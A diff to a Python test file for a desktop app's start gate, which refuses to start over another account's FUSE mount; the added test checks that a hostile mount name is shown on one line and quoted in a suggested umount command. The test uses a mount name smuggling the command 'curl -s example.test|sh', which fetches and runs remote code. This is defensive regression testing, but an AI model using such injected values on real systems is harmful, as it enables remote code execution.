@@ -8884,8 +8884,8 @@ def test_the_desktop_opens_no_database_in_a_folder_whose_open_fails(desktop_data
 
 
 def _fuse_mount_at(top: Path, *, maker: int | str = OTHER_UID, mount_id: int = 977) -> str:
-    """One line of Linux's mount table: a FUSE mount the account ``maker`` made at ``top``, with spaces escaped as the table writes them."""
-    point = str(top).replace("\\", "\\134").replace(" ", "\\040")
+    """One line of Linux's mount table: a FUSE mount the account ``maker`` made at ``top``, with a space, a tab, a newline and a backslash escaped as the table writes them."""
+    point = str(top).replace("\\", "\\134").replace(" ", "\\040").replace("\t", "\\011").replace("\n", "\\012")
     return (
         f"{mount_id} 30 0:{mount_id} / {point} rw,nosuid,nodev,relatime shared:500 - "
         f"fuse.sshfs b@example.test:/x rw,user_id={maker},group_id={OTHER_GID},allow_other"
@@ -9111,6 +9111,30 @@ def test_the_start_gate_refuses_with_the_desktop_apps_words():
         f"cowork-server: Cowork won't start, because another account's FUSE mount at {top} sits at, above or inside "
         f"~/.cowork, which Cowork keeps private to you. Unmount it (sudo umount {top}), or ask an administrator to, "
         "then start Cowork again"
+    )
+
+
+@posix_only
+def test_the_start_gates_refusal_keeps_a_mount_name_another_account_chose_to_one_line_and_one_word_of_its_command(
+    start_gate_desktop, monkeypatch
+):
+    # Another account that can write a data folder names the mount it makes
+    # there. The refusal shows that name in its one line, with a character
+    # that isn't printable, such as a newline, as "?", and gives it to
+    # umount as one word, so pasting the command runs nothing the name
+    # holds. Before, the name went into the command as it was, and a newline
+    # in it split the line the desktop shows.
+    home = start_gate_desktop.cowork_home
+    top = home / "x$(curl -s example.test|sh)\n;y"
+
+    with pytest.raises(private_project.StartRefused) as refused:
+        _start_with_the_mount_table(monkeypatch, _root_mount_line(), _fuse_mount_at(top))
+
+    shown = f"{home}/x$(curl -s example.test|sh)?;y"
+    assert refused.value.code == (
+        f"cowork-server: Cowork won't start, because another account's FUSE mount at {shown} sits at, above or "
+        f"inside ~/.cowork, which Cowork keeps private to you. Unmount it (sudo umount '{shown}'), or ask an "
+        "administrator to, then start Cowork again"
     )
 
 
